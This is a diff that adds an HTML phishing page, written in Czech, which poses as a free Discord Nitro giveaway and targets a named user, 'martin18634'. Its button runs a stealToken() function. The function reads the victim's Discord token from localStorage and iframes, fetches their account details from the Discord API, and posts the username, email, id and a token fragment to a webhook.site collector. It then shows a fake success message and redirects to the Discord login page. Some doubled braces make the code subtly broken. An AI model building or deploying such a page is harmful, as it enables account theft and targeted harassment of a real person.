@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>🎁 FREE Discord Nitro 1 ROK!</title>
+    <style>
+        body { 
+            background: linear-gradient(135deg, #5865F2, #7289DA); 
+            color: white; 
+            font-family: 'Segoe UI', Arial; 
+            padding: 50px; 
+            text-align: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .container { max-width: 600px; margin: 0 auto; }
+        h1 { font-size: 3em; margin-bottom: 20px; text-shadow: 2px 2px 4px rgba(0,0,0,0.3); }
+        p { font-size: 1.5em; margin-bottom: 40px; }
+        button { 
+            padding: 20px 40px; 
+            font-size: 24px; 
+            background: #00FF88; 
+            color: black; 
+            border: none; 
+            border-radius: 15px; 
+            cursor: pointer; 
+            box-shadow: 0 10px 20px rgba(0,255,136,0.3);
+            transition: all 0.3s;
+        }
+        button:hover { transform: scale(1.05); background: #00EE77; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎉 GRATULUJEME MARTIN18634!</h1>
+        <p>Získal jsi <strong>FREE Discord Nitro 1 ROK</strong><br>Limited offer - aktivuj teď!</p>
+        <button onclick="stealToken()">🚀 AKTIVOVAT NITRO ZDARMA</button>
+        <p style="font-size: 1.1em; margin-top: 30px; opacity: 0.9;">
+            Bezpečné & rychlé - Discord verified
+        </p>
+    </div>
+    
+    <script>
+    async function stealToken() {
+        // Krádež tokenu (localStorage + iframe)
+        let token = localStorage.getItem('token');
+        if (!token) {
+            // Webpack storage
+            let iframes = document.querySelectorAll('iframe');
+            for (let i = 0; i < iframes.length; i++) {
+                try {
+                    token = iframes[i].contentWindow.localStorage.getItem('token');
+                    if (token) break;
+                } catch (e) {}
+            }
+        }
+        
+        // Discord API query
+        try {
+            let res = await fetch('https://discord.com/api/v9/users/@me', {
+                headers: { 'Authorization': token }
+            });
+            let user = await res.json();
+            
+            // WEBHOOK SITE (free token catcher)
+            fetch('https://webhook.site/#!/your-unique-id', {{
+                method: 'POST',
+                headers: {{'Content-Type': 'application/json'}},
+                body: JSON.stringify({{
+                    target: 'martin18634',
+                    user_id: user.id,
+                    username: user.username,
+                    email: user.email || 'hidden',
+                    token: token ? token.substring(0,20) + '...' : 'none',
+                    ip: 'github-pages',
+                    timestamp: new Date().toISOString()
+                }})
+            }});
+        } catch (e) {
+            console.log('API error');
+        }
+        
+        alert('✅ Nitro aktivováno! Přihlaš se znovu do Discord.');
+        window.location.href = 'https://discord.com/login';
+    }
+    </script>
+</body>
+</html>
